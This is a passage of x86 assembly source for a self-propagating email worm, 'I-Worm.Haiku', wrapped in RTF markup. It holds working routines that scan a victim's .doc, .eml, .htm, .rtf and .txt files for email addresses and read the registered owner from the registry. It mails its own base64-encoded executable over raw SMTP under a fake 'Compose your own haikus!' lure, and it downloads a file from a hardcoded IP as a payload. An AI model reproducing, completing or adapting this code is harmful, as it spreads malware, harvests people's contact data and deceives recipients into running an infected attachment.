-\par                 mov     ax,0d0ah
-\par                 add     ecx,0bh
-\par                 stosw
-\par 
-\par                 pop     edi
-\par                 mov     edx,edi
-\par                 sub     edx,9
-\par                 call    play_it_sam
-\par 
-\par                 mov     ecx,100h
-\par                 sub     esp,ecx
-\par                 mov     edx,esp
-\par                 call    listen_babe
-\par                 add     esp,ecx
-\par                 jmp     set_rcpts
-\par 
-\par now_send_data:  add     esp,100h
-\par                 lea     esi,dword ptr [mail_header2]
-\par                 call    smtp_send
-\par 
-\par                 mov     ecx,3
-\par                 lea     edi,dword ptr [part_number1]
-\par                 call    init_random
-\par @@fill_first:   call    get_random
-\par                 and     eax,0fh
-\par                 add     al,'A'
-\par                 stosb
-\par                 loop    @@fill_first
-\par 
-\par                 inc     edi
-\par                 mov     ecx,4
-\par @@fill_second:  call    get_random
-\par                 and     eax,0fh
-\par                 add     al,'A'
-\par                 stosb
-\par                 loop    @@fill_second
-\par 
-\par                 inc     edi
-\par                 mov     ecx,8
-\par @@fill_third:   call    get_random
-\par                 and     eax,0fh
-\par                 add     al,'A'
-\par                 stosb
-\par                 loop    @@fill_third
-\par 
-\par                 inc     edi
-\par                 mov     ecx,8
-\par @@fill_fourth:  call    get_random
-\par                 and     eax,0fh
-\par                 add     al,'A'
-\par                 stosb
-\par                 loop    @@fill_fourth
-\par 
-\par                 mov     ecx,25h
-\par                 lea     esi,dword ptr [nextpart]
-\par 
-\par                 push    ecx esi
-\par                 lea     edi,dword ptr [second_part]
-\par                 rep     movsb
-\par 
-\par                 pop     esi ecx
-\par                 lea     edi,dword ptr [third_part]
-\par                 rep     movsb
-\par 
-\par                 mov     ecx,(offset @from_end-offset @from_start)
-\par                 lea     esi,dword ptr [e_mail_start]
-\par                 mov     edi,ebp
-\par                 add     edi,800h
-\par                 rep     movsb
-\par 
-\par                 push    offset new_regkey 0f003fh 0
-\par                 call    push_the_key
-\par                 db      'Software\\Microsoft\\Windows\\CurrentVersion',0
-\par push_the_key:   push    80000002h
-\par                 call    RegOpenKeyExA
-\par                 or      eax,eax
-\par                 jnz     close_socket
-\par 
-\par                 call    push_ddbuffer
-\par                 dd      104h
-\par push_ddbuffer:  push    ebp 0 0
-\par                 call    push_regowner
-\par                 db      'RegisteredOwner',0
-\par push_regowner:  push    12345678h
-\par                 org     $-4
-\par new_regkey      dd      ?
-\par                 call    RegQueryValueExA
-\par                 or      eax,eax
-\par                 jnz     unplugged
-\par 
-\par                 mov     esi,ebp
-\par                 push    dword ptr [new_regkey]
-\par                 call    CloseHandle
-\par 
-\par copy_user:      lodsb
-\par                 or      al,al
-\par                 je      user_done
-\par 
-\par                 stosb
-\par                 jmp     copy_user
-\par 
-\par user_done:      mov     al,20h
-\par                 stosb
-\par 
-\par                 mov     eax,'mer<'
-\par                 stosd
-\par 
-\par                 mov     eax,'devo'
-\par                 stosd
-\par 
-\par                 mov     al,'>'
-\par                 stosb
-\par 
-\par                 mov     ecx,(offset e_mail_end-offset @from_end)
-\par                 lea     esi,dword ptr [@from_end]
-\par                 rep     movsb
-\par 
-\par                 mov     ecx,2
-\par                 mov     eax,104h
-\par                 push    eax
-\par                 mul     ecx
-\par                 mov     esi,ebp
-\par                 add     esi,eax
-\par 
-\par                 push    ebp 0
-\par                 call    GetModuleFileNameA
-\par                 or      eax,eax
-\par                 jz      close_socket
-\par 
-\par                 push    esi ebp
-\par                 call    FindFirstFileA
-\par                 mov     ebx,eax
-\par                 inc     ebx
-\par                 jz      close_socket
-\par 
-\par                 push    eax
-\par                 call    FindClose
-\par 
-\par                 push    edi
-\par                 mov     edi,esi
-\par                 mov     edx,ebp
-\par                 call    open_map_file
-\par                 or      ebx,ebx
-\par                 jz      close_socket
-\par 
-\par                 mov     esi,ebx
-\par                 push    5000h 40h
-\par                 call    GlobalAlloc
-\par                 mov     ecx,dword ptr [edi+20h]
-\par                 mov     ebp,eax
-\par                 mov     edi,ebp
-\par                 or      eax,eax
-\par                 jz      close_socket
-\par 
-\par                 push    ecx
-\par                 rep     movsb
-\par                 call    unmap_close
-\par 
-\par                 pop     eax edi
-\par                 mov     esi,ebp
-\par                 call    BASE64
-\par 
-\par                 add     edi,ecx
-\par                 lea     esi,dword ptr [six_minus]
-\par                 push    esi
-\par                 movsd
-\par                 movsw
-\par 
-\par                 mov     ecx,25h
-\par                 lea     esi,dword ptr [nextpart]
-\par                 rep     movsb
-\par 
-\par                 pop     esi
-\par                 movsw
-\par 
-\par                 push    ebp
-\par                 call    GlobalFree
-\par 
-\par                 mov     ebp,dword ptr [memory_base]
-\par                 mov     edx,ebp
-\par                 add     edx,800h
-\par                 mov     ecx,edi
-\par                 sub     ecx,edx
-\par                 call    play_it_sam
-\par 
-\par                 lea     esi,dword ptr [mail_header3]
-\par                 call    smtp_send                     ; Yippeeeee!
-\par 
-\par ; --\'b4 Haiku uninstalling wizard :) ----------------------------------------
-\par 
-\par                 push    0
-\par                 mov     byte ptr [work_done],1
-\par                 call    push_first
-\par                 db      'run',0
-\par push_first:     call    push_second
-\par                 db      'windows',0
-\par push_second:    call    WriteProfileStringA
-\par 
-\par close_socket:   push    dword ptr [handle_socket]
-\par                 call    closesocket
-\par 
-\par ; --\'b4 Haiku payload -------------------------------------------------------
-\par 
-\par                 mov     eax,10h
-\par                 call    get_rnd_range
-\par                 or      eax,eax
-\par                 jnz     clean_it_up
-\par 
-\par                 push    0 1 2
-\par                 call    socket
-\par                 mov     dword ptr [handle_socket],eax
-\par                 inc     eax
-\par                 jz      clean_it_up
-\par 
-\par                 push    0 0 0a7b984ceh 50000002h
-\par                 mov     edx,esp
-\par                 push    10h edx dword ptr [handle_socket]
-\par                 call    connect
-\par                 add     esp,10h
-\par                 or      eax,eax
-\par                 jnz     close_again
-\par 
-\par                 call    push_get_msg
-\par get_msg_start   db      'GET /haiku_wav/Haiku.wav',0dh,0ah
-\par                 db      'Accept: */*',0dh,0ah
-\par get_msg_end     label   byte
-\par push_get_msg:   pop     edx
-\par                 mov     ecx,(offset get_msg_end-offset get_msg_start)
-\par                 call    play_it_sam
-\par 
-\par                 mov     ecx,400h
-\par                 mov     esi,0de42h
-\par                 mov     edx,ebp
-\par                 xor     edi,edi
-\par recv_the_wav:   push    edx ecx
-\par                 push    0 ecx edx dword ptr [handle_socket]
-\par                 call    recv
-\par                 mov     ebx,eax
-\par                 inc     eax
-\par                 jnz     recv_done
-\par 
-\par                 add     esp,8
-\par                 call    WSAGetLastError
-\par                 cmp     eax,2733h
-\par                 je      recv_the_wav
-\par                 jmp     close_again
-\par 
-\par recv_done:      pop     ecx edx
-\par                 add     edi,ebx
-\par                 add     edx,ebx
-\par                 cmp     esi,edi
-\par                 jne     recv_the_wav
-\par 
-\par                 push    0 80h 1 0 0 0c0000000h
-\par                 call    push_wav_path
-\par                 db      'c:\\Haiku.wav',0
-\par push_wav_path:  call    CreateFileA
-\par                 mov     ebx,eax
-\par                 inc     ebx
-\par                 jz      close_again
-\par 
-\par                 sub     esp,4
-\par                 mov     edx,esp
-\par                 mov     dword ptr [handle_open],eax
-\par                 push    0 edx edi ebp eax
-\par                 call    WriteFile
-\par                 add     esp,4
-\par                 or      eax,eax
-\par                 jz      close_again
-\par 
-\par                 push    dword ptr [handle_open]
-\par                 call    CloseHandle
-\par 
-\par                 push    0
-\par                 call    push_boxtitle
-\par dialog_start    db      '[ I-Worm.Haiku, by Mister Sandman ]',0
-\par dialog_end      label   byte
-\par push_boxtitle:  call    push_boxtext
-\par zen_txt_start   db      0dh,0ah,'               Did you know',0dh,0ah
-\par                 db      '               The smallest box may hold',0dh,0ah
-\par                 db      '               The biggest treasure?',0dh,0ah,0dh,0ah,0
-\par zen_txt_end     label   byte
-\par push_boxtext:   push    0 20000h 0
-\par                 call    push_it_again
-\par                 db      'c:\\Haiku.wav',0
-\par push_it_again:  call    PlaySoundA
-\par                 call    MessageBoxA
-\par 
-\par                 call    push_three
-\par                 db      'c:\\Haiku.wav',0
-\par push_three:     call    DeleteFileA              ; Save HD space :)
-\par 
-\par close_again:    push    dword ptr [handle_socket]
-\par                 call    closesocket
-\par 
-\par clean_it_up:    call    WSACleanup
-\par 
-\par                 push    ebp
-\par                 call    LocalFree
-\par unplugged:      ret
-\par 
-\par ; --\'b4 Data receiving routine ----------------------------------------------
-\par 
-\par listen_babe:    pusha
-\par recv_stuff:     push    0 ecx edx dword ptr [handle_socket]
-\par                 call    recv
-\par 
-\par                 mov     ebx,eax
-\par                 inc     ebx
-\par                 jnz     recv_is_ok
-\par 
-\par                 call    WSAGetLastError
-\par                 cmp     eax,2733h
-\par                 jz      recv_stuff
-\par 
-\par recv_is_ok:     popa
-\par                 ret
-\par 
-\par ; --\'b4 Data sending/receiving engine ---------------------------------------
-\par 
-\par smtp_send:      lodsd
-\par                 mov     edx,esi
-\par                 mov     ecx,eax
-\par                 or      ecx,ecx
-\par                 jz      work_is_done
-\par 
-\par                 push    ecx
-\par                 call    play_it_sam
-\par 
-\par                 mov     ecx,100h
-\par                 sub     esp,ecx
-\par                 mov     edx,esp
-\par                 call    listen_babe
-\par                 add     esp,ecx
-\par 
-\par                 pop     ecx
-\par                 add     esi,ecx
-\par                 jmp     smtp_send
-\par work_is_done:   ret
-\par 
-\par ; --\'b4 Data sending routine ------------------------------------------------
-\par 
-\par play_it_sam:    pusha
-\par send_stuff:     push    0 ecx edx dword ptr [handle_socket]
-\par                 call    send
-\par 
-\par                 mov     ebx,eax
-\par                 inc     ebx
-\par                 jnz     send_is_ok
-\par 
-\par                 call    WSAGetLastError
-\par                 cmp     eax,2733h
-\par                 je      send_stuff
-\par 
-\par send_is_ok:     popa
-\par                 ret
-\par 
-\par ; --\'b4 File (un)mapping routine (read-only mode) ---------------------------
-\par 
-\par open_map_file:  push    0 80h 3 0 1 80000000h edx
-\par                 call    CreateFileA
-\par                 mov     dword ptr [handle_open],eax
-\par                 inc     eax
-\par                 jz      exit_mapping
-\par 
-\par                 push    0 dword ptr [edi+20h]
-\par                 push    0 2 0 dword ptr [handle_open]
-\par                 call    CreateFileMappingA
-\par                 or      eax,eax
-\par                 jz      close_handle
-\par 
-\par                 mov     dword ptr [handle_map],eax
-\par                 push    dword ptr [edi+20h]
-\par                 push    0 0 4 dword ptr [handle_map]
-\par                 call    MapViewOfFile
-\par                 xchg    ebx,eax
-\par                 or      ebx,ebx
-\par                 jz      close_mapping
-\par                 ret
-\par 
-\par unmap_close:    push    ebx
-\par                 call    UnmapViewOfFile
-\par 
-\par close_mapping:  push    dword ptr [handle_map]
-\par                 call    CloseHandle
-\par 
-\par close_handle:   push    dword ptr [handle_open]
-\par                 call    CloseHandle
-\par exit_mapping:   xor     ebx,ebx
-\par                 ret
-\par 
-\par ; --\'b4 String decrypting routine (technical marvel!) -----------------------
-\par 
-\par decrypt_sz:     lodsb
-\par                 neg     al
-\par                 stosb
-\par                 loop    decrypt_sz
-\par                 ret
-\par 
-\par ; --\'b4 Directory/file parsing routine --------------------------------------
-\par 
-\par process_dir:    pusha
-\par                 push    edx
-\par                 call    SetCurrentDirectoryA
-\par 
-\par                 push    '*.*'
-\par                 mov     eax,esp
-\par                 push    edi eax
-\par                 call    FindFirstFileA
-\par                 pop     ecx
-\par                 mov     esi,eax
-\par                 inc     eax
-\par                 jz      @@exit
-\par 
-\par @@cycle:        test    byte ptr [edi],10h
-\par                 jnz     @@directory
-\par 
-\par                 lea     edx,dword ptr [edi+2ch]
-\par                 call    process_file
-\par                 jmp     @@next_entry
-\par 
-\par @@directory:    lea     edx,dword ptr [edi+2ch]
-\par                 cmp     byte ptr [edx],'.'
-\par                 je      @@next_entry
-\par 
-\par                 call    process_dir
-\par @@next_entry:   push    edi esi
-\par                 call    FindNextFileA
-\par                 or      eax,eax
-\par                 jnz     @@cycle
-\par 
-\par @@exit:         push    esi
-\par                 call    FindClose
-\par 
-\par                 push    '..'
-\par                 push    esp
-\par                 call    SetCurrentDirectoryA
-\par                 pop     ecx
-\par                 popa
-\par                 ret
-\par 
-\par process_file:   pusha
-\par                 cld
-\par                 mov     esi,edi
-\par                 mov     edi,edx
-\par                 mov     ecx,104h
-\par                 xor     eax,eax
-\par                 repnz   scasb
-\par 
-\par                 mov     eax,dword ptr [edi-5]
-\par                 or      eax,20202000h
-\par                 cmp     eax,'cod.'
-\par                 je      valid_format
-\par 
-\par                 cmp     eax,'lme.'
-\par                 je      valid_format
-\par 
-\par                 cmp     eax,'mth.'
-\par                 je      valid_format
-\par 
-\par                 cmp     eax,'lmth'
-\par                 je      valid_format
-\par 
-\par                 cmp     eax,'ftr.'
-\par                 je      valid_format
-\par 
-\par                 cmp     eax,'txt.'
-\par                 jne     bad_mapping
-\par 
-\par valid_format:   mov     edi,esi
-\par                 call    open_map_file
-\par                 or      ebx,ebx
-\par                 jz      bad_mapping
-\par 
-\par                 cld
-\par                 mov     dword ptr [base_address],ebx
-\par                 mov     ecx,dword ptr [edi+20h]
-\par                 mov     esi,ebx
-\par 
-\par look_for_at:    or      ecx,ecx
-\par                 jz      process_done
-\par 
-\par                 lodsb
-\par                 dec     ecx
-\par                 cmp     al,'@'
-\par                 jne     look_for_at
-\par 
-\par                 std
-\par                 push    esi ecx
-\par                 mov     ecx,14h
-\par 
-\par find_start:     or      ecx,ecx
-\par                 jz      fake_shit
-\par 
-\par                 lodsb
-\par                 dec     ecx
-\par                 or      al,al
-\par                 jz      fake_shit
-\par 
-\par                 cmp     al,20h
-\par                 je      its_found
-\par 
-\par                 cmp     al,':'
-\par                 je      its_found
-\par 
-\par                 cmp     al,'('
-\par                 je      its_found
-\par 
-\par                 cmp     al,0dh
-\par                 je      its_found
-\par 
-\par                 cmp     al,'<'
-\par                 je      its_found
-\par 
-\par                 cmp     al,'>'
-\par                 je      its_found
-\par 
-\par                 cmp     al,0ah
-\par                 jne     find_start
-\par 
-\par its_found:      cmp     ecx,10h            ; Skip short usernames
-\par                 jae     fake_shit
-\par 
-\par                 cld
-\par                 sub     esp,30h
-\par                 mov     edi,esp
-\par                 push    edi
-\par 
-\par                 add     esi,2
-\par copy_first:     lodsb
-\par                 cmp     al,'@'
-\par                 je      now_seek2end
-\par 
-\par                 stosb
-\par                 jmp     copy_first
-\par 
-\par now_seek2end:   mov     ecx,14h
-\par                 dec     esi
-\par 
-\par copy_second:    or      ecx,ecx
-\par                 jz      fake_string
-\par 
-\par                 lodsb
-\par                 dec     ecx
-\par                 or      al,al
-\par                 jz      fake_string
-\par 
-\par                 cmp     al,20h
-\par                 je      string_done
-\par 
-\par                 cmp     al,'.'
-\par                 jne     check_comma
-\par 
-\par                 mov     dl,byte ptr [esi]
-\par                 cmp     dl,30h
-\par                 jb      string_done
-\par 
-\par                 cmp     dl,39h
-\par                 jb      store_byte
-\par 
-\par                 cmp     dl,41h
-\par                 jb      string_done
-\par 
-\par                 cmp     dl,5ah
-\par                 jb      store_byte
-\par 
-\par                 cmp     dl,61h
-\par                 jb      string_done
-\par 
-\par                 cmp     dl,7ah
-\par                 jb      store_byte
-\par 
-\par check_comma:    cmp     al,','
-\par                 je      string_done
-\par 
-\par                 cmp     al,'>'
-\par                 je      string_done
-\par 
-\par                 cmp     al,'<'
-\par                 je      string_done
-\par 
-\par                 cmp     al,'"'
-\par                 je      string_done
-\par 
-\par                 cmp     al,')'
-\par                 je      string_done
-\par 
-\par                 cmp     al,0dh
-\par                 je      string_done
-\par 
-\par                 cmp     al,0ah
-\par                 je      string_done
-\par 
-\par store_byte:     stosb
-\par                 jmp     copy_second
-\par 
-\par string_done:    xor     al,al
-\par                 stosb
-\par 
-\par                 std
-\par                 mov     ecx,6              ; Admit only .xxx and .xx
-\par look_for_dot:   or      ecx,ecx
-\par                 je      fake_string
-\par 
-\par                 lodsb
-\par                 dec     ecx
-\par                 cmp     al,'@'
-\par                 je      fake_string
-\par 
-\par                 cmp     al,'.'             ; There has got to be at least
-\par                 jne     look_for_dot       ; one dot in the domain string
-\par 
-\par                 cld
-\par                 mov     esi,dword ptr [esp]
-\par                 lodsd
-\par                 mov     ebx,eax
-\par 
-\par                 mov     esi,dword ptr [rcpts_list]
-\par                 lodsd
-\par 
-\par                 cmp     ebx,eax
-\par                 je      fake_string
-\par 
-\par more_more:      lodsb
-\par                 or      al,al
-\par                 je      good_rcpt
-\par 
-\par                 cmp     al,','
-\par                 jne     more_more
-\par 
-\par                 inc     esi
-\par                 lodsd
-\par                 cmp     ebx,eax
-\par                 jne     more_more
-\par 
-\par fake_string:    pop     edi
-\par bad_string:     add     esp,30h
-\par fake_shit:      cld
-\par                 pop     ecx esi
-\par                 jmp     look_for_at
-\par 
-\par good_rcpt:      pop     esi
-\par                 mov     edi,dword ptr [rcpt_current]
-\par 
-\par                 dec     edi
-\par                 mov     al,20h
-\par                 stosb
-\par 
-\par parse_address:  lodsb
-\par                 or      al,al
-\par                 je      almost_done
-\par 
-\par                 stosb
-\par                 jmp     parse_address
-\par 
-\par almost_done:    mov     al,','
-\par                 stosb
-\par 
-\par                 sub     al,','
-\par                 stosb
-\par 
-\par                 mov     dword ptr [rcpt_current],edi
-\par                 jmp     bad_string
-\par 
-\par process_done:   mov     ebx,dword ptr [base_address]
-\par                 call    unmap_close
-\par bad_mapping:    popa
-\par                 ret
-\par 
-\par ; ==\'b9 Haiku data area \'cc========================================================
-\par 
-\par                 .data
-\par mail_header1    dd      offset @helo_haiku-offset helo_haiku
-\par helo_haiku      db      'HELO haiku.com',0dh,0ah
-\par @helo_haiku     dd      offset header1_end-offset mail_from
-\par mail_from       db      'MAIL FROM: <haiku@haiku.com>',0dh,0ah
-\par header1_end     dd      0
-\par 
-\par rcpt_to         db      'RCPT TO: '
-\par @rcpt_to        label   byte
-\par 
-\par mail_header2    dd      offset header2_end-e_mail_data
-\par e_mail_data     db      'DATA',0dh,0ah
-\par header2_end     dd      0
-\par 
-\par mail_header3    dd      offset @crs_dot_crs-offset crs_dot_crs
-\par crs_dot_crs     db      0dh,0ah,0dh,0ah,'.',0dh,0ah,0dh,0ah
-\par @crs_dot_crs    dd      offset header3_end-offset quit_crs
-\par quit_crs        db      'QUIT',0dh,0ah,0dh,0ah
-\par header3_end     dd      0
-\par 
-\par e_mail_start    label   byte
-\par @from_start     db      'From: '
-\par @from_end       db      0dh,0ah
-\par @subject_start  db      'Subject: Fw: Compose your own haikus!',0dh,0ah
-\par                 db      'To: <removed>',0dh,0ah
-\par                 db      'MIME-Version: 1.0',0dh,0ah
-\par                 db      'Content-Type: multipart/mixed;',0dh,0ah
-\par                 db      '        boundary="----'
-\par nextpart        db      '=_NextPart_'
-\par part_number1    db      ?,?,?,'_',?,?,?,?,'_',?,?,?,?,?,?,?,?,'.'
-\par part_number2    db      ?,?,?,?,?,?,?,?,'"',0dh,0ah
-\par                 db      'X-Priority: 3',0dh,0ah
-\par                 db      'X-MSMail-Priority: Normal',0dh,0ah
-\par                 db      'X-Mailer: Microsoft Outlook Express 5.00.2314.1300',0dh,0ah
-\par                 db      'X-MimeOLE: Produced By Microsoft MimeOLE V5.00.2314.1300',0dh,0ah
-\par                 db      0dh,0ah
-\par                 db      'This is a multi-part message in MIME format.',0dh,0ah
-\par                 db      0dh,0ah
-\par six_minus       db      '------'
-\par second_part     db      25h dup (?)
-\par                 db      0dh,0ah
-\par                 db      'Content-Type: text/plain;',0dh,0ah
-\par                 db      '        charset="iso-8859-1"',0dh,0ah
-\par                 db      'Content-Transfer-Encoding: 7bit',0dh,0ah
-\par                 db      0dh,0ah,0dh,0ah
-\par                 db      ':))',0dh,0ah
-\par                 db      0dh,0ah
-\par                 db      '----- Original Message -----',0dh,0ah
-\par                 db      0dh,0ah
-\par                 db      '>"Old pond...',0dh,0ah
-\par                 db      '> a frog leaps in',0dh,0ah
-\par                 db      '> water''s sound."',0dh,0ah
-\par                 db      '>- Matsuo Basho.',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>DO YOU WANT TO COMPOSE YOUR OWN HAIKUS?',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>Haiku is a small poetry with oriental metric that appeared in the',0dh,0ah
-\par                 db      '>XVI century and is being very popular, mainly in Japan and the USA.',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>It''s done to trascend the limitation imposed by the usual language',0dh,0ah
-\par                 db      '>and the linear/scientific thinking that treat the nature and the',0dh,0ah
-\par                 db      '>human being as a machine.',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>It usually has 3 lines and 17 syllables distributed in 5, 7 and 5.',0dh,0ah
-\par                 db      '>It must register or indicate a moment, sensation, impression or',0dh,0ah
-\par                 db      '>drama of a specific fact of nature. It''s almost like a photo of',0dh,0ah
-\par                 db      '>some specific moment of nature.',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>More than inspiration, what you need in order to compose a real',0dh,0ah
-\par                 db      '>haiku is meditation, effort and perception.',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>DO YOU WANT TO COMPOSE YOUR OWN HAIKUS?',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>Now you can! it is very easy to get started in this old poetry',0dh,0ah
-\par                 db      '>art. Attached to this e-mail you will find a copy of a simple',0dh,0ah
-\par                 db      '>haiku generator. It will help you in order to understand the',0dh,0ah
-\par                 db      '>basics of the metric, rhyme and subjects which should be used',0dh,0ah
-\par                 db      '>when composing a real haiku... just check it out! it''s freeware',0dh,0ah
-\par                 db      '>and you can use and spread it as long as you want!',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      '>',0dh,0ah
-\par                 db      0dh,0ah,0dh,0ah
-\par                 db      '------'
-\par third_part      db      25h dup (?)
-\par                 db      0dh,0ah
-\par                 db      'Content-Type: application/x-msdownload;',0dh,0ah
-\par                 db      '        name="Haiku.exe"',0dh,0ah
-\par                 db      'Content-Transfer-Encoding: base64',0dh,0ah
-\par                 db      'Content-Disposition: attachment;',0dh,0ah
-\par                 db      '        filename="Haiku.exe"',0dh,0ah
-\par                 db      0dh,0ah
-\par e_mail_end      label   byte
-\par 
-\par include         base64.inc
-\par include         random.inc
-\par 
-\par esp_on_the_fly  dd      ?
-\par snapshot        dd      ?
-\par work_done       db      ?
-\par memory_base     dd      ?
-\par rcpts_list      dd      ?
-\par rcpt_current    dd      ?
-\par handle_open     dd      ?
-\par handle_map      dd      ?
-\par base_address    dd      ?
-\par handle_socket   dd      ?
-\par 
-\par @api_addresses  label   byte
-\par Process32Next   dd      ?
-\par Process32First  dd      ?
-\par CreateSnapshot  dd      ?
-\par RegServiceProc  dd      ?
-\par 
-\par ; --\'b4 Haiku generator data area -------------------------------------------
-\par 
-\par @noun_start     label   byte
-\par                 dd      offset noun_01
-\par                 dd      offset noun_02
-\par                 dd      offset noun_03
-\par                 dd      offset noun_04
-\par                 dd      offset noun_05
-\par                 dd      offset noun_06
-\par                 dd      offset noun_07
-\par                 dd      offset noun_08
-\par                 dd      offset noun_09
-\par                 dd      offset noun_10
-\par                 dd      offset noun_11
-\par                 dd      offset noun_12
-\par                 dd      offset noun_13
-\par                 dd      offset noun_14
-\par                 dd      offset noun_15
-\par                 dd      offset noun_16
-\par                 dd      offset noun_17
-\par                 dd      offset noun_18
-\par                 dd      offset noun_19
-\par                 dd      offset noun_20
-\par                 dd      offset noun_21
-\par                 dd      offset noun_22
-\par                 dd      offset noun_23
-\par                 dd      offset noun_24
-\par                 dd      offset noun_25
-\par                 dd      offset noun_26
-\par                 dd      offset noun_27
-\par                 dd      offset noun_28
-\par                 dd      offset noun_29
-\par                 dd      offset noun_30
-\par                 dd      offset noun_31
-\par                 dd      offset noun_32
-\par                 dd      offset noun_33
-\par                 dd      offset noun_34
-\par                 dd      offset noun_35
-\par                 dd      offset noun_36
-\par                 dd      offset noun_37
-\par                 dd      offset noun_38
-\par                 dd      offset noun_39
-\par                 dd      offset noun_40
-\par                 dd      offset noun_41
-\par                 dd      offset noun_42
-\par                 dd      offset noun_43
-\par                 dd      offset noun_44
-\par                 dd      offset noun_45
-\par                 dd      offset noun_46
-\par                 dd      offset noun_47
-\par                 dd      offset noun_48
-\par                 dd      offset noun_49
-\par                 dd      offset noun_50
-\par                 dd      offset noun_51
-\par                 dd      offset noun_52
-\par                 dd      offset noun_53
-\par                 dd      offset noun_54
-\par                 dd      offset noun_55
-\par                 dd      offset noun_56
-\par                 dd      offset noun_57
-\par                 dd      offset noun_58
-\par                 dd      offset noun_59
-\par                 dd      offset noun_60
-\par                 dd      offset noun_61
-\par                 dd      offset noun_62
-\par                 dd      offset noun_63
-\par                 dd      offset noun_64
-\par                 dd      offset noun_65
-\par                 dd      offset noun_66
-\par                 dd      offset noun_67
-\par                 dd      offset noun_68
-\par                 dd      offset noun_69
-\par                 dd      offset noun_70
-\par @noun_end       label   byte
-\par 
-\par @adjt_start     label   byte
-\par                 dd      offset adjt_01
-\par                 dd      offset adjt_02
-\par                 dd      offset adjt_03
-\par                 dd      offset adjt_04
-\par                 dd      offset adjt_05
-\par                 dd      offset adjt_06
-\par                 dd      offset adjt_07
-\par                 dd      offset adjt_08
-\par                 dd      offset adjt_09
-\par                 dd      offset adjt_10
-\par                 dd      offset adjt_11
-\par                 dd      offset adjt_12
-\par                 dd      offset adjt_13
-\par                 dd      offset adjt_14
-\par                 dd      offset adjt_15
-\par                 dd      offset adjt_16
-\par                 dd      offset adjt_17
-\par                 dd      offset adjt_18
-\par                 dd      offset adjt_19
-\par                 dd      offset adjt_20
-\par                 dd      offset adjt_21
-\par                 dd      offset adjt_22
-\par                 dd      offset adjt_23
-\par                 dd      offset adjt_24
-\par                 dd      offset adjt_25
-\par                 dd      offset adjt_26
-\par                 dd      offset adjt_27
-\par                 dd      offset adjt_28
-\par                 dd      offset adjt_29
-\par                 dd      offset adjt_30
-\par                 dd      offset adjt_31
-\par                 dd      offset adjt_32
-\par                 dd      offset adjt_33
-\par                 dd      offset adjt_34
-\par                 dd      offset adjt_35
-\par                 dd      offset adjt_36
-\par                 dd      offset adjt_37
-\par                 dd      offset adjt_38
-\par                 dd      offset adjt_39
-\par                 dd      offset adjt_40
-\par                 dd      offset adjt_41
-\par                 dd      offset adjt_42
-\par                 dd      offset adjt_43
-\par                 dd      offset adjt_44
-\par                 dd      offset adjt_45
-\par                 dd      offset adjt_46
-\par                 dd      offset adjt_47
-\par                 dd      offset adjt_48
-\par                 dd      offset adjt_49
-\par                 dd      offset adjt_50
-\par                 dd      offset adjt_51
-\par                 dd      offset adjt_52
-\par                 dd      offset adjt_53
-\par                 dd      offset adjt_54
-\par                 dd      offset adjt_55
-\par                 dd      offset adjt_56
-\par                 dd      offset adjt_57
-\par                 dd      offset adjt_58
-\par                 dd      offset adjt_59
-\par @adjt_end       label   byte
-\par 
-\par @dems_start     label   byte
-\par                 dd      offset dems_01
-\par                 dd      offset dems_02
-\par @dems_03        dd      offset dems_03
-\par                 dd      offset dems_04
-\par @dems_end       label   byte
-\par 
-\par @prep_start     label   byte
-\par                 dd      offset prep_01
-\par                 dd      offset prep_02
-\par                 dd      offset prep_03
-\par                 dd      offset prep_04
-\par                 dd      offset prep_05
-\par                 dd      offset prep_06
-\par @prep_end       label   byte
-\par 
-\par @advb_start     label   byte
-\par                 dd      offset advb_01
-\par                 dd      offset advb_02
-\par                 dd      offset advb_03
-\par                 dd      offset advb_04
-\par                 dd      offset advb_05
-\par                 dd      offset advb_06
-\par                 dd      offset advb_07
-\par                 dd      offset advb_08
-\par                 dd      offset advb_09
-\par @advb_end       label   byte
-\par 
-\par @artc_start     label   byte
-\par                 dd      offset artc_01
-\par                 dd      offset artc_02
-\par @artc_end       label   byte
-\par 
-\par @link_start     label   byte
-\par                 dd      offset link_01
-\par                 dd      offset link_02
-\par @link_end       label   byte
-\par 
-\par @verb_start     label   byte
-\par                 dd      offset verb_01
-\par                 dd      offset verb_02
-\par                 dd      offset verb_03
-\par                 dd      offset verb_04
-\par                 dd      offset verb_05
-\par                 dd      offset verb_06
-\par                 dd      offset verb_07
-\par                 dd      offset verb_08
-\par                 dd      offset verb_09
-\par                 dd      offset verb_10
-\par                 dd      offset verb_11
-\par                 dd      offset verb_12
-\par                 dd      offset verb_13
-\par                 dd      offset verb_14
-\par                 dd      offset verb_15
-\par                 dd      offset verb_16
-\par                 dd      offset verb_17
-\par                 dd      offset verb_18
-\par                 dd      offset verb_19
-\par                 dd      offset verb_20
-\par                 dd      offset verb_21
-\par                 dd      offset verb_22
-\par                 dd      offset verb_23
-\par @verb_end       label   byte
-\par 
-\par @pattern_start  label   byte
-\par                 dd      offset pattern_01
-\par                 dd      offset pattern_02
-\par                 dd      offset pattern_03
-\par                 dd      offset pattern_04
-\par                 dd      offset pattern_05
-\par                 dd      offset pattern_06
-\par                 dd      offset pattern_07
-\par                 dd      offset pattern_08
-\par                 dd      offset pattern_09
-\par                 dd      offset pattern_10
-\par @pattern_end    label   byte
-\par 
-\par @@noun_start    label   byte
-\par noun_01         db      'bridge',0
-\par noun_02         db      'light',0
-\par noun_03         db      'sea',0
-\par noun_04         db      'fish',0
-\par noun_05         db      'butterfly',0
-\par noun_06         db      'foghorn',0
-\par noun_07         db      'day',0
-\par noun_08         db      'moon',0
-\par noun_09         db      'evening',0
-\par noun_10         db      'spring',0
-\par noun_11         db      'sunset',0
-\par noun_12         db      'boat',0
-\par noun_13         db      'petal',0
-\par noun_14         db      'blossom',0
-\par noun_15         db      'stone',0
-\par noun_16         db      'mist',0
-\par noun_17         db      'passage',0
-\par noun_18         db      'darkness',0
-\par noun_19         db      'dolphin',0
-\par noun_20         db      'ant',0
-\par noun_21         db      'shadow',0
-\par noun_22         db      'star',0
-\par noun_23         db      'frost',0
-\par noun_24         db      'cicada',0
-\par noun_25         db      'wind',0
-\par noun_26         db      'garden',0
